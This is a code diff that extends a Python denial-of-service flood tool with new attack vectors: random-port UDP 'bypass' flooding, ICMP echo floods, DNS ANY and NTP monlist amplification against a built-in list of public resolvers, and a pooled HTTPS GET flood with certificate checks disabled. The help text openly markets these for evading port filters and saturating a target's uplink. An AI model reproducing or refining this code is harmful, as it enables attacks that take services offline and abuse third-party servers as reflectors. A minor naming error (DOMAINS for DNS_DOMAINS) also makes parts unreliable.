@@ -23,6 +23,7 @@ import select
 import shutil
 import signal
 import socket
+import ssl
 import struct
 import sys
 import time
@@ -38,7 +39,7 @@ except ImportError:                                   # Windows
     HAVE_TTY = False
 
 # ------------------------------------------------------------------ tuning --
-SEND_BATCH   = 64          # packets per sender before a stop check
+SEND_BATCH   = 256         # packets per send loop before a stop check
 ROTATE       = 100_000     # packets before a socket is reopened
 BLOBS        = 128         # UDP payload pool (power of two)
 SYN_POOL     = 8192        # pre-built SYN packets per worker (power of two)
@@ -49,6 +50,13 @@ DEFAULT_SIZE = MTU_MAX                          # max payload that avoids frag
 DEFAULT_THR  = min(max(CPU * 8, 32), 128)       # 8 per core, floored and capped
 DEFAULT_PROC = min(max(CPU, 1), 8)              # one per core, capped
 MAX_THR      = 512
+HTTP_THR     = min(max(CPU * 4, 16), 64)  # L7 needs workers: a connect blocks a thread
+HTTP_PROC    = 1                          # http is connect-bound, not CPU-bound
+POOL_DEF     = min(max(CPU // 2, 4), 16)  # sockets per worker - the kernel drains N at once
+POOL_MAX     = 32
+ICMP_POOL    = 4096
+DLIST        = 64                         # targets ring for the amplification modes
+MIXED_SLOTS  = 2                          # slots per worker when udp/syn share the worker
 MAX_PROC     = 64
 DEFAULT_BUF  = 8 << 20
 TCP_OPTS     = bytes((2, 4, 0x05, 0xB4, 1, 1, 3, 3, 7, 4, 2, 1))
@@ -56,9 +64,12 @@ SYN_FLAGS    = 0x02
 MC_PORT      = 25565
 PROTO        = 767
 HTTP_PORT    = 80
-HTTP_POOL    = 512         # pre-built GET requests per worker
-HTTP_BATCH   = 32          # requests per burst before a stop check
-HTTP_TIMEOUT = 0.6         # connect/recv guard so one dead peer cannot stall
+HTTP_POOL    = 512         # pre-built GET requests per worker (power of two)
+HTTP_BATCH   = 48          # requests per pump before a stop check
+HTTP_SLOTS   = 8           # parallel handshakes per worker - no single peer stalls us
+HTTP_TIMEOUT = 0.25        # per-slot connect/read guard, overridable with --timeout
+TLS_PORTS    = (443, 8443, 9443, 2053, 2083, 2087, 2096, 2098)
+MIN_TLS_TIMEOUT = 1.2      # floor for TLS - a handshake is not one packet
 RCVBUF       = 1 << 19     # response buffer, drained so the peer never blocks us
 HOST_NAME    = None        # Host header for the http vector, set from the domain
 
@@ -98,10 +109,10 @@ PORT_INFO = {
     22:    ("SSH", "L4", "syn"),
     23:    ("Telnet", "L4", "syn"),
     25:    ("SMTP", "L7", "syn"),
-    53:    ("DNS", "L4", "udp"),
+    53:    ("DNS", "L4", "dns"),
     80:    ("HTTP", "L7", "http"),
     110:   ("POP3", "L7", "syn"),
-    123:   ("NTP", "L4", "udp"),
+    123:   ("NTP", "L4", "ntp"),
     143:   ("IMAP", "L7", "syn"),
     443:   ("HTTPS / TLS", "L7", "http"),
     445:   ("SMB", "L4", "syn"),
@@ -121,14 +132,18 @@ PORT_INFO = {
     25565: ("Minecraft Java", "L4/L7", "udp"),
 }
 
-MODE_ORDER = ("udp", "syn", "http", "both", "all")
+MODE_ORDER = ("udp", "bypass", "syn", "http", "dns", "ntp", "icmp", "both", "all")
 
 VECTOR_HELP = (
-    ("udp",   "L4",    "raw volume - games 25565 / 27015, VoIP 3478, DNS 53, memcached"),
-    ("syn",   "L4",    "connection table - any TCP service: 22, 80, 443, 3306, 3389"),
-    ("http",  "L7",    "application layer - web only: 80, 443, 8080, works behind proxies"),
-    ("both",  "L4",    "udp + syn together - game servers and mixed stacks"),
-    ("all",   "L4+L7", "udp + syn + http - a target you know nothing about"),
+    ("udp",    "L4",    "raw volume - games 25565 / 27015, VoIP 3478, DNS 53, memcached"),
+    ("bypass", "L4",    "same volume, random port each packet - slips past port filters"),
+    ("syn",    "L4",    "connection table - any TCP service: 22, 80, 443, 3306, 3389"),
+    ("http",   "L7",    "application layer - web only: 80, 8080, https on 443"),
+    ("dns",    "L4",    "DNS amplification - a resolver with recursion open answers big"),
+    ("ntp",    "L4",    "NTP monlist amplification - old time servers, 123"),
+    ("icmp",   "L3",    "ping echo flood - tiny, cheap, hits any host at all"),
+    ("both",   "L4",    "udp + syn together - game servers and mixed stacks"),
+    ("all",    "L4+L7", "every volume vector at once - a target you know nothing about"),
 )
 
 
@@ -136,6 +151,10 @@ def suggest_mode(port):
     """Preselect a vector from the port, not from guesswork."""
     if not port:
         return "udp"
+    if port == 53:
+        return "dns"
+    if port == 123:
+        return "ntp"
     info = PORT_INFO.get(port)
     return info[2] if info else "syn"
 
@@ -564,95 +583,142 @@ def srv_lookup(name):
 
 # ----------------------------------------------------------------- senders --
 class Sender:
+    """Common plumbing: a pool of sockets, built once, used round-robin.
+
+    A single socket serialises on its own send queue; a pool is what the stack
+    can drain in parallel and it is the whole point of the engine. Nothing in
+    the hot loop waits - a full buffer raises BlockingIOError and the packet is
+    counted, so the worker never stalls on the kernel.
+    """
     syn = False
     http = False
     sndbuf = DEFAULT_BUF
 
-    def open(self):
+    def __init__(self, socks):
+        self.n = 0
+        self.si = 0
+        self.dead = 0
+        self.count = max(1, min(int(socks or POOL_DEF), POOL_MAX))
+        self.socks = []
+
+    def _mk(self):
         raise NotImplementedError
+
+    def open(self):
+        self.close()
+        for _ in range(self.count):
+            try:
+                self.socks.append(self._mk())
+            except OSError:
+                self.dead += 1
+                break
+        return bool(self.socks)
+
+    def close(self):
+        for s in self.socks:
+            if s is None:
+                continue
+            try:
+                s.close()
+            except OSError:
+                pass
+        self.socks = []
+
+    def _swap(self, i):
+        """Replace one broken socket, keeping the pool the same size."""
+        try:
+            self.socks[i].close()
+        except (OSError, AttributeError):
+            pass
+        try:
+            self.socks[i] = self._mk()
+        except OSError:
+            self.dead += 1
+            self.socks[i] = None
 
     def burst(self, n):
         raise NotImplementedError
 
-    def close(self):
-        try:
-            self.sock.close()
-        except OSError:
-            pass
-
-    def _rotate(self):
-        self.close()
-        self.idx = 0
-        try:
-            self.open()
-        except OSError:
-            self.sock = None
-
 
 class UdpSender(Sender):
-    def __init__(self, ip, port, size, seed, sndbuf):
+    def __init__(self, ip, port, size, seed, sndbuf, socks, bypass=False):
+        super().__init__(socks)
         self.rng = random.Random(seed)
         self.ip, self.port, self.size, self.sndbuf = ip, port, size, sndbuf
-        self.n = self.idx = 0
+        self.bypass = bypass
+        self.idx = 0
         self.pool = [self._blob() for _ in range(BLOBS)]
         self.ports = None
-        if port is None:
+        if port is None and not bypass:
             self.ports = list(range(1, 65536))
             self.rng.shuffle(self.ports)
 
     def _blob(self):
         return os.urandom(self.size or self.rng.randint(1, MTU_MAX))
 
-    def open(self):
+    def _mk(self):
         s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.setblocking(False)
         try:
             s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, self.sndbuf)
         except OSError:
             pass
-        self.sock = s
+        return s
+
+    def _dst(self):
+        if self.bypass:
+            return (self.ip, self.rng.randint(1, 65535))
+        ports = self.ports
+        if ports is not None:
+            self.idx += 1
+            if self.idx >= len(ports):
+                self.idx = 0
+            return (self.ip, ports[self.idx])
+        return (self.ip, self.port)
 
     def burst(self, n):
-        if getattr(self, "sock", None) is None:
-            try:
-                self.open()
-            except OSError:
-                return 0, 0, 1
-        sock, mask = self.sock, BLOBS - 1
+        if not self.socks and not self.open():
+            return 0, 0, 1
+        socks, mask = self.socks, BLOBS - 1
         b = p = e = 0
         for _ in range(n):
             self.n += 1
-            if self.ports is not None:
-                self.idx += 1
-                if self.idx >= len(self.ports):
-                    self.idx = 0
-                dst = (self.ip, self.ports[self.idx])
-            else:
-                dst = (self.ip, self.port)
             data = self.pool[self.n & mask]
+            self.si += 1
+            if self.si >= len(socks):
+                self.si = 0
+            sock = socks[self.si]
+            if sock is None:
+                e += 1
+                continue
             try:
-                sock.sendto(data, dst)
+                sock.sendto(data, self._dst())
                 b += len(data)
                 p += 1
+            except BlockingIOError:
+                e += 1
             except OSError:
                 e += 1
+                self._swap(self.si)
             if not self.n & 8191:
                 self.pool[self.n & mask] = self._blob()
         if not self.n % ROTATE:
-            self._rotate()
+            self.open()
         return b, p, e
 
 
 class SynSender(Sender):
     syn = True
 
-    def __init__(self, ip, port, seed, sndbuf, src_mode, prefix, local):
+    def __init__(self, ip, port, seed, sndbuf, src_mode, prefix, local, socks):
+        super().__init__(socks)
         self.rng = random.Random(seed)
         self.dst = socket.inet_aton(ip)
         self.addr = (ip, 0)
         self.dport = port
         self.sndbuf = sndbuf
         self.src_mode, self.prefix, self.local = src_mode, prefix, local
-        self.n = self.idx = 0
+        self.idx = 0
         self.pool = [self._build() for _ in range(SYN_POOL)]
 
     def _src(self):
@@ -677,7 +743,7 @@ class SynSender(Sender):
         iph = iph[:10] + struct.pack("!H", csum16(iph)) + iph[12:]
         return iph + tcp
 
-    def open(self):
+    def _mk(self):
         s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_TCP)
         s.setsockopt(socket.IPPROTO_IP, socket.IP_HDRINCL, 1)
         try:
@@ -691,56 +757,232 @@ class SynSender(Sender):
                         else socket.inet_ntoa(local_ip(self.addr[0])), 0))
             except OSError:
                 pass
-        self.sock = s
+        return s
 
     def burst(self, n):
-        if getattr(self, "sock", None) is None:
-            try:
-                self.open()
-            except OSError:
-                return 0, 0, 1
-        sock, mask = self.sock, SYN_POOL - 1
+        if not self.socks and not self.open():
+            return 0, 0, 1
+        socks, mask = self.socks, SYN_POOL - 1
         b = p = e = 0
         for _ in range(n):
             self.n += 1
             self.idx = (self.idx + 1) & mask
             data = self.pool[self.idx]
+            self.si += 1
+            if self.si >= len(socks):
+                self.si = 0
+            sock = socks[self.si]
+            if sock is None:
+                e += 1
+                continue
             try:
                 sock.sendto(data, self.addr)
                 b += len(data)
                 p += 1
+            except BlockingIOError:
+                e += 1
             except OSError:
                 e += 1
+                self._swap(self.si)
             if not self.n % SYN_REBUILD:
                 self.pool[self.idx] = self._build()
         if not self.n % ROTATE:
-            self._rotate()
+            self.open()
+        return b, p, e
+
+
+class IcmpSender(Sender):
+    """ICMP echo - cheapest thing that reaches any host, raw socket needed."""
+
+    def __init__(self, ip, seed, sndbuf, socks):
+        super().__init__(socks)
+        self.rng = random.Random(seed)
+        self.addr = (ip, 0)
+        self.sndbuf = sndbuf
+        self.pid = os.getpid() & 0xFFFF
+        self.idx = 0
+        self.pool = [self._build() for _ in range(ICMP_POOL)]
+
+    def _build(self):
+        r = self.rng
+        seq = r.getrandbits(16)
+        pay = os.urandom(r.randint(24, 96))
+        data = struct.pack("!BBHHH", 8, 0, 0, self.pid, seq) + pay
+        ck = csum16(data + (b"\x00" if len(data) & 1 else b""))
+        return struct.pack("!BBHHH", 8, 0, ck, self.pid, seq) + pay
+
+    def _mk(self):
+        s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP)
+        try:
+            s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, self.sndbuf)
+        except OSError:
+            pass
+        if os.name == "nt":
+            try:
+                s.bind(("", 0))
+            except OSError:
+                pass
+        return s
+
+    def burst(self, n):
+        if not self.socks and not self.open():
+            return 0, 0, 1
+        socks, mask = self.socks, ICMP_POOL - 1
+        b = p = e = 0
+        for _ in range(n):
+            self.n += 1
+            self.idx = (self.idx + 1) & mask
+            data = self.pool[self.idx]
+            self.si += 1
+            if self.si >= len(socks):
+                self.si = 0
+            sock = socks[self.si]
+            if sock is None:
+                e += 1
+                continue
+            try:
+                sock.sendto(data, self.addr)
+                b += len(data)
+                p += 1
+            except BlockingIOError:
+                e += 1
+            except OSError:
+                e += 1
+                self._swap(self.si)
+            if not self.n % 4096:
+                self.pool[self.idx] = self._build()
+        if not self.n % ROTATE:
+            self.open()
+        return b, p, e
+
+
+REFLECTORS = ("8.8.8.8", "8.8.4.4", "1.1.1.1", "1.0.0.1", "9.9.9.9",
+              "208.67.222.222", "208.67.220.220", "64.6.64.6", "74.82.42.42",
+              "156.154.70.1", "156.154.71.1", "84.200.69.80", "8.26.56.26",
+              "77.88.8.8", "76.76.2.0", "185.228.168.9", "94.140.14.14")
+
+DNS_DOMAINS = ("google.com", "facebook.com", "amazon.com", "cloudflare.com",
+               "microsoft.com", "apple.com", "github.com", "youtube.com",
+               "wikipedia.org", "netflix.com", "instagram.com", "twitch.tv")
+
+
+class AmpSender(Sender):
+    """DNS / NTP amplification.
+
+    Small query out, big answer in - the answer is what eats the target's
+    uplink. Sent to a public resolver by default, or straight at the target
+    when the target itself is the resolver (`to_target`).
+    """
+
+    def __init__(self, ip, port, seed, sndbuf, socks, proto, to_target=False):
+        super().__init__(socks)
+        self.rng = random.Random(seed)
+        self.proto = proto
+        self.sndbuf = sndbuf
+        self.dport = port or (53 if proto == "dns" else 123)
+        self.targets = [ip] if to_target else list(REFLECTORS)
+        self.idx = 0
+        if proto == "dns":
+            self.pool = [self._query() for _ in range(DLIST)]
+        else:
+            self.pool = [b"\x17\x00\x03\x2a" + b"\x00" * 228]
+
+    def _query(self):
+        r = self.rng
+        name = f"{r.getrandbits(24):x}.{r.choice(DOMAINS)}"
+        pkt = struct.pack("!HHHHHH", r.getrandbits(16), 0x0100, 1, 0, 0, 0)
+        for part in name.split("."):
+            pkt += bytes((len(part),)) + part.encode()
+        return pkt + b"\x00" + struct.pack("!HH", 255, 1)   # ANY
+
+    def _mk(self):
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.setblocking(False)
+        try:
+            s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, self.sndbuf)
+        except OSError:
+            pass
+        return s
+
+    def burst(self, n):
+        if not self.socks and not self.open():
+            return 0, 0, 1
+        socks, mask = self.socks, len(self.pool) - 1
+        tg, rng = self.targets, self.rng
+        b = p = e = 0
+        for _ in range(n):
+            self.n += 1
+            if len(tg) > 1:
+                dst = (tg[rng.randrange(len(tg))], self.dport)
+            else:
+                dst = (tg[0], self.dport)
+            data = self.pool[self.n & mask]
+            self.si += 1
+            if self.si >= len(socks):
+                self.si = 0
+            sock = socks[self.si]
+            if sock is None:
+                e += 1
+                continue
+            try:
+                sock.sendto(data, dst)
+                b += len(data)
+                p += 1
+            except BlockingIOError:
+                e += 1
+            except OSError:
+                e += 1
+                self._swap(self.si)
+        if not self.n % 4096 and mask:
+            self.pool[self.n & mask] = self._query()
+        if not self.n % ROTATE:
+            self.open()
         return b, p, e
 
 
 class HttpSender(Sender):
-    """L7 GET flood - a real TCP handshake and request per burst.
+    """L7 GET flood over HTTP or HTTPS - blocking sockets, no select().
 
-    Each worker owns its socket. keep-alive reuses the connection and drains the
-    response so the peer cannot block us; per-request reconnects on every hit so
-    the target sees a new connection each time.
+    A blocking connect/send in its own thread is the fastest thing stdlib
+    offers: no readiness round trip, no per-request bookkeeping. The pool
+    keeps several handshakes in flight so one slow peer does not brake the
+    worker. Every request writes the counters immediately, so a stall shows
+    on screen inside a second.
     """
 
     http = True
 
-    def __init__(self, ip, port, seed, keepalive, host=None):
+    def __init__(self, ip, port, seed, keepalive, host=None, tls=False, ctr=None,
+                 timeout=HTTP_TIMEOUT, slots=HTTP_SLOTS):
+        super().__init__(slots)
         self.rng = random.Random(seed)
-        self.addr = (ip, port or HTTP_PORT)
+        self.addr = (ip, port or (TLS_PORTS[0] if tls else HTTP_PORT))
+        self.port = self.addr[1]
         self.host = host or ip
         self.keepalive = keepalive
-        self.n = self.reconn = 0
-        self.sock = None
+        self.tls = tls
+        self.ctr = ctr
+        # a TLS handshake needs a real round trip, plain gets the tight guard
+        self.timeout = max(timeout, MIN_TLS_TIMEOUT) if tls else timeout
+        self.reconn = 0
         self.pool = [self._req() for _ in range(HTTP_POOL)]
+        self.drain = min(self.timeout, 0.6)
+        self.sni = self.host if not is_ipv4(self.host) else None
+        self.ctx = None
+        if tls:
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            try:
+                ctx.set_ciphers("DEFAULT:@SECLEVEL=1")
+            except ssl.SSLError:
+                pass
+            self.ctx = ctx
 
     def _req(self):
         r = self.rng
-        port = self.addr[1]
-        host = self.host if port == HTTP_PORT else f"{self.host}:{port}"
+        bare = self.port == HTTP_PORT or self.port in TLS_PORTS
+        host = self.host if bare else f"{self.host}:{self.port}"
         path = r.choice(PATHS)
         if r.random() < 0.7:
             path += f"?q={r.getrandbits(40):x}"
@@ -753,69 +995,76 @@ class HttpSender(Sender):
                 f"Referer: http://{host}/\r\n"
                 f"Connection: {conn}\r\n\r\n").encode("latin-1", "replace")
 
-    def open(self):
+    def _mk(self):
         s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-        s.settimeout(HTTP_TIMEOUT)
+        s.settimeout(self.timeout)
         try:
             s.setsockopt(socket.SOL_SOCKET, socket.SO_RCVBUF, RCVBUF)
         except OSError:
             pass
-        try:
-            s.connect(self.addr)
-        except OSError:
-            s.close()
-            self.sock = None
-            return
-        self.sock = s
+        s.connect(self.addr)
+        if self.tls:
+            s = self.ctx.wrap_socket(s, server_hostname=self.sni)
+            s.settimeout(self.timeout)
+        return s
 
-    def _drop(self):
-        if self.sock is not None:
-            try:
-                self.sock.close()
-            except OSError:
-                pass
-            self.sock = None
-        self.reconn += 1
-
-    def _drain(self):
-        sock = self.sock
-        if sock is None:
-            return
+    def _drop(self, i):
         try:
-            while sock.recv(65536, socket.MSG_DONTWAIT):
-                pass
-        except (BlockingIOError, OSError, ValueError):
+            self.socks[i].close()
+        except (OSError, AttributeError):
             pass
+        self.socks[i] = None
 
     def burst(self, n):
-        mask = HTTP_POOL - 1
-        b = p = e = 0
+        if not self.socks and not self.open():
+            self.ctr.add(0, 0, 1, False, True)
+            return
+        pool, keep, ctr = self.pool, self.keepalive, self.ctr
+        b = p = e = t = 0
         for _ in range(n):
-            if self.sock is None:
+            while len(self.socks) < self.count:
+                self.socks.append(None)
+            self.si += 1
+            if self.si >= self.count:
+                self.si = 0
+            i = self.si
+            sock = self.socks[i]
+            if sock is None:
                 try:
-                    self.open()
+                    sock = self.socks[i] = self._mk()
+                except socket.timeout:
+                    t += 1
+                    continue
                 except OSError:
-                    self.reconn += 1
-                if self.sock is None:
                     e += 1
                     continue
             self.n += 1
-            self.pool[self.n & mask] = self._req()
-            data = self.pool[self.n & mask]
+            data = pool[self.n & (HTTP_POOL - 1)]
             try:
-                self.sock.sendall(data)
+                sock.sendall(data)
                 b += len(data)
                 p += 1
+                if not keep:
+                    # read the first byte back, then close cleanly - closing on
+                    # unread data makes the peer see an RST instead of a reply
+                    sock.settimeout(self.drain)
+                    try:
+                        sock.recv(1024)
+                    except OSError:
+                        pass
+                    self._drop(i)
+                    self.reconn += 1
+            except socket.timeout:
+                t += 1
+                self._drop(i)
             except OSError:
                 e += 1
-                self._drop()
-                continue
-            if not self.keepalive:
-                self._drop()
-            elif not self.n & 31:
-                self._drain()
-        self._drain()
-        return b, p, e
+                self._drop(i)
+        ctr.add(b, p, e, False, True)
+        if t:
+            ctr.to.value += t
+            ctr.rc.value += self.reconn
+            self.reconn = 0
 
 
 # ----------------------------------------------------------------- workers --
@@ -823,15 +1072,25 @@ def worker(cfg, stop, ctr, seed):
     chans = []
     for kind in cfg["channels"]:
         try:
-            if kind == "udp":
-                c = UdpSender(cfg["ip"], cfg["port"], cfg["size"], seed, cfg["sndbuf"])
+            if kind in ("udp", "bypass"):
+                c = UdpSender(cfg["ip"], cfg["port"], cfg["size"], seed, cfg["sndbuf"],
+                              cfg["pool"], kind == "bypass")
                 c.open()
             elif kind == "syn":
                 c = SynSender(cfg["ip"], cfg["port"], seed, cfg["sndbuf"],
-                              cfg["syn_src"], cfg["prefix"], cfg["local"])
+                              cfg["syn_src"], cfg["prefix"], cfg["local"], cfg["pool"])
+                c.open()
+            elif kind == "icmp":
+                c = IcmpSender(cfg["ip"], seed, cfg["sndbuf"], cfg["pool"])
+                c.open()
+            elif kind in ("dns", "ntp"):
+                c = AmpSender(cfg["ip"], cfg["port"], seed, cfg["sndbuf"], cfg["pool"],
+                              kind, cfg.get("to_target", False))
                 c.open()
             else:
-                c = HttpSender(cfg["ip"], cfg["port"], seed, cfg["keepalive"], cfg.get("host"))
+                c = HttpSender(cfg["ip"], cfg["port"], seed, cfg["keepalive"],
+                               cfg.get("host"), cfg.get("tls", False), ctr,
+                               cfg.get("timeout") or HTTP_TIMEOUT, cfg.get("slots", HTTP_SLOTS))
                 c.open()
         except (OSError, MemoryError):
             ctr.dead.value += 1
@@ -842,10 +1101,10 @@ def worker(cfg, stop, ctr, seed):
     try:
         while not stop.is_set():
             for c in chans:
-                ctr.add(*c.burst(HTTP_BATCH if c.http else SEND_BATCH), c.syn, c.http)
                 if c.http:
-                    ctr.rc.value += c.reconn
-                    c.reconn = 0
+                    c.burst(HTTP_BATCH)          # writes the counters itself
+                else:
+                    ctr.add(*c.burst(SEND_BATCH), c.syn, False)
     finally:
         for c in chans:
             c.close()
@@ -886,6 +1145,7 @@ class Counters:
         self.hb = mp.Value("Q", 0, lock=False)
         self.hp = mp.Value("Q", 0, lock=False)
         self.rc = mp.Value("Q", 0, lock=False)
+        self.to = mp.Value("Q", 0, lock=False)
 
     def add(self, b, p, e, syn, http=False):
         self.b.value += b
@@ -916,14 +1176,21 @@ def spark(hist):
     return "".join(out)
 
 
-def verdict(ok, fail, busy):
+def verdict(ok, fail, to):
     """Honest read of the last sample window, from measured syscall outcomes."""
-    total = ok + fail
+    total = ok + fail + to
     if not total:
-        return (paint("○ idle", DIM), "no syscalls in the last second")
+        return (paint("○ idle", DIM), "nothing attempted in the last second")
     ratio = ok / total
-    if ratio >= 0.995:
-        return (grad("● healthy"), "every sendto was accepted by the kernel")
+    if not ok and to >= fail:
+        return (paint("○ silent", PINK),
+                "connects time out - nothing answers on that port, try -m udp or -m syn")
+    if to > ok:
+        return (paint("● slow", PURP), "more handshakes time out than finish - raise --timeout")
+    if ratio >= 0.99:
+        return (grad("● healthy"), "every send was accepted by the kernel")
+    if not fail:
+        return (paint("● flaky", PURP), "some handshakes time out - raise --timeout or lower -n")
     if ratio >= 0.90:
         return (paint("● flaky", PURP), "some sends are being refused")
     if ratio >= 0.50:
@@ -934,8 +1201,9 @@ def verdict(ok, fail, busy):
 def monitor(ctr, stop, show_syn, show_http, box):
     from collections import deque
     hist = deque([0.0] * 32, maxlen=32)
-    pb = pp = psp = pe = psb = phb = php = prc = 0
+    pb = pp = psp = pe = psb = phb = php = prc = pto = 0
     peak = 1.0
+    peak_pps = 0.0
     t0 = last = time.monotonic()
     first = True
     while not stop.is_set():
@@ -943,30 +1211,39 @@ def monitor(ctr, stop, show_syn, show_http, box):
         now = time.monotonic()
         dt = now - last or 1.0
         cb, cp, ce = ctr.b.value, ctr.p.value, ctr.err.value
+        cto = ctr.to.value
         csb, csp = ctr.sb.value, ctr.sp.value
         chb, chp, crc = ctr.hb.value, ctr.hp.value, ctr.rc.value
         ok_p, fail_p = max(cp - pp, 0), max(ce - pe, 0)
+        to_p = max(cto - pto, 0)
         mbps, pps = max(cb - pb, 0) / dt / 1e6, ok_p / dt
         peak = max(peak, mbps)
+        if pps > peak_pps:
+            peak_pps = pps
         box[0] += max(cb - pb, 0)
         box[1] += ok_p
         box[2] += fail_p
+        box[3] += to_p
         hist.append(pps)
         el = int(now - t0)
 
-        tag, why = verdict(ok_p, fail_p, cp)
+        tag, why = verdict(ok_p, fail_p, to_p)
         l0 = ("  " + grad(f"{mbps:>8,.2f}") + paint(" Mb/s ", GREY) + bar(mbps, peak)
-              + grad(f"{pps:>11,.0f}") + paint(" pps sent", GREY))
+              + grad(f"{pps:>11,.0f}") + paint(" pps sent", GREY)
+              + paint("  ·  peak ", GREY) + grad(f"{peak_pps:,.0f}", PURP, PINK))
+        tot = box[0]
+        tot_txt = f"{tot / 1e6:,.2f} Mb" if tot < 1e9 else f"{tot / 1e9:,.2f} Gb"
         l1 = ("  " + paint(f"{el // 60:02d}:{el % 60:02d}", DIM)
-              + paint("  ·  total ", GREY) + grad(f"{box[0] / 1e9:,.2f} Gb", CYAN, PURP)
-              + paint("  ·  refused ", GREY) + paint(f"{fail_p}/{dt:.0f}".split("/")[0], GREY))
+              + paint("  ·  total ", GREY) + grad(tot_txt, CYAN, PURP)
+              + paint("  ·  fail ", GREY) + paint(f"{fail_p:,}", GREY))
         if show_syn:
             l1 += (paint("  ·  syn ", GREY) + grad(f"{max(csp - psp, 0) / dt:,.0f}", PURP, PINK)
                    + paint(" pps", GREY))
         if show_http:
             l1 += (paint("  ·  http ", GREY) + grad(f"{max(chp - php, 0) / dt:,.0f}", CYAN, PURP)
                    + paint(" req/s", GREY)
-                   + paint("  ·  reconn ", GREY) + paint(f"{max(crc - prc, 0):,}", GREY))
+                   + paint("  ·  reconn ", GREY) + paint(f"{max(crc - prc, 0):,}", GREY)
+                   + paint("  ·  to ", GREY) + paint(f"{to_p:,}", GREY))
         l1 += "  ·  " + tag
         if ctr.dead.value:
             l1 += paint(f"  ·  dead {ctr.dead.value}", PINK)
@@ -977,11 +1254,59 @@ def monitor(ctr, stop, show_syn, show_http, box):
         sys.stdout.write(f"{EL}\r{l0}\n{EL}\r{l1}\n{EL}\r{l2}")
         sys.stdout.flush()
         pb, pp, pe, psb, psp, last = cb, cp, ce, csb, csp, now
+        pto = cto
         phb, php, prc = chb, chp, crc
     print()
 
 
 # -------------------------------------------------------------------- main --
+TUNING = (
+    ("net.core.wmem_max", "16777216"),
+    ("net.core.rmem_max", "16777216"),
+    ("net.core.wmem_default", "8388608"),
+    ("net.core.rmem_default", "8388608"),
+    ("net.core.netdev_max_backlog", "50000"),
+    ("net.ipv4.tcp_tw_reuse", "1"),
+    ("net.ipv4.ip_local_port_range", "1024 65535"),
+)
+
+
+def tune_kernel(force=False):
+    """Raise the socket buffer ceilings - they cap throughput before the app does."""
+    if os.name == "nt" or sys.platform != "linux":
+        return
+    if not force:
+        cur = sysctl("net.core.wmem_max")
+        print("  " + paint("kernel buffers", GREY) + paint(f"  wmem_max {cur or '?'}", DIM))
+        if not args_yes():
+            idx = menu("KERNEL", [
+                ("tune", "wmem/rmem 16 MB, backlog 50000, port range 1024-65535"),
+                ("skip", "leave the system as it is"),
+            ])
+            if idx != 0:
+                return
+    ok = 0
+    for key, val in TUNING:
+        if os.system(f"sysctl -w {key}={val} >/dev/null 2>&1") == 0:
+            ok += 1
+    if ok:
+        print("  " + paint(f"tuned {ok}/{len(TUNING)} sysctls", CYAN))
+    else:
+        print("  " + paint("sysctl unavailable - run as root to tune", PINK))
+
+
+def sysctl(key):
+    try:
+        with open("/proc/sys/" + key.replace(".", "/")) as fh:
+            return fh.read().strip()
+    except OSError:
+        return None
+
+
+def args_yes():
+    return getattr(args_yes, "v", False)
+
+
 def pick_target():
     global HOST_NAME
     header()
@@ -1092,15 +1417,22 @@ def pick_settings(ip, port, kind, args):
             ("port", paint(f"{port or 'all'}", WHITE)),
             ("why", paint(why, GREY)),
         ], foot=[paint("the help list is out of the way now", DIM)])
-    chans = {"udp": ["udp"], "syn": ["syn"], "http": ["http"],
+    chans = {"udp": ["udp"], "bypass": ["bypass"], "syn": ["syn"], "http": ["http"],
+             "dns": ["dns"], "ntp": ["ntp"], "icmp": ["icmp"],
              "both": ["udp", "syn"], "all": ["udp", "syn", "http"]}[mode]
 
     if "http" in chans and not port:
         port = HTTP_PORT
         warn(f"no port given - using {HTTP_PORT} for the http vector")
+    if mode == "dns" and not port:
+        port = 53
+    if mode == "ntp" and not port:
+        port = 123
+    if mode in ("icmp",):
+        port = None
     if args.size:
         size = args.size
-    elif mode == "syn":
+    elif mode in ("syn", "icmp"):
         size = 0
     elif mode == "http":
         size = HTTP_BATCH
@@ -1110,12 +1442,15 @@ def pick_settings(ip, port, kind, args):
         print()
         size = ask_int("bytes per packet", DEFAULT_SIZE, 1, MTU_MAX, " B")
 
+    http_only = chans == ["http"]
+    d_thr = HTTP_THR if http_only else DEFAULT_THR
+    d_proc = HTTP_PROC if http_only else DEFAULT_PROC
     print()
     if args.max or args.yes:
-        threads, procs = args.threads or DEFAULT_THR, args.procs or DEFAULT_PROC
+        threads, procs = args.threads or d_thr, args.procs or d_proc
     else:
-        threads = args.threads or ask_int("threads per process", DEFAULT_THR, 1, MAX_THR)
-        procs = args.procs or ask_int("processes", DEFAULT_PROC, 1, MAX_PROC)
+        threads = args.threads or ask_int("threads per process", d_thr, 1, MAX_THR)
+        procs = args.procs or ask_int("processes", d_proc, 1, MAX_PROC)
 
     keepalive = False
     if "http" in chans and (args.http_mode or args.max or args.yes):
@@ -1131,13 +1466,14 @@ def pick_settings(ip, port, kind, args):
         keepalive = idx == 1
 
     syn_src, prefix, local, fallback = "random", None, None, None
-    if "syn" in chans and not can_raw():
+    raw_need = [k for k in chans if k in ("syn", "icmp")]
+    if raw_need and not can_raw():
         fallback = ("run the terminal as Administrator" if os.name == "nt"
                     else "run with sudo")
-        rest = [k for k in ("udp", "http") if k in chans]
-        mode = "both" if rest == ["udp", "http"] else (rest[0] if rest else "udp")
+        chans = [k for k in chans if k not in ("syn", "icmp")]
+        mode = "both" if chans == ["udp", "http"] else (chans[0] if chans else "udp")
         size = size or DEFAULT_SIZE
-        warn(f"no raw socket - {fallback} for syn · continuing without it")
+        warn(f"no raw socket - {fallback} for {'/'.join(raw_need)} · continuing without it")
     if "syn" in chans:
         syn_src = args.syn_src or "random"
         if args.syn_src is None and not (args.max or args.yes):
@@ -1164,22 +1500,31 @@ def pick_settings(ip, port, kind, args):
         ("payload", paint("http GET" if mode == "http" else
                           (f"{size} B" if size else "random 1-1472 B"), WHITE)),
         ("workers", paint(f"{procs} × {threads}", WHITE)),
+        ("sockets", paint(f"{args.pool or POOL_DEF} per worker", WHITE)),
         ("source", paint(syn_src if "syn" in chans else "n/a", WHITE)),
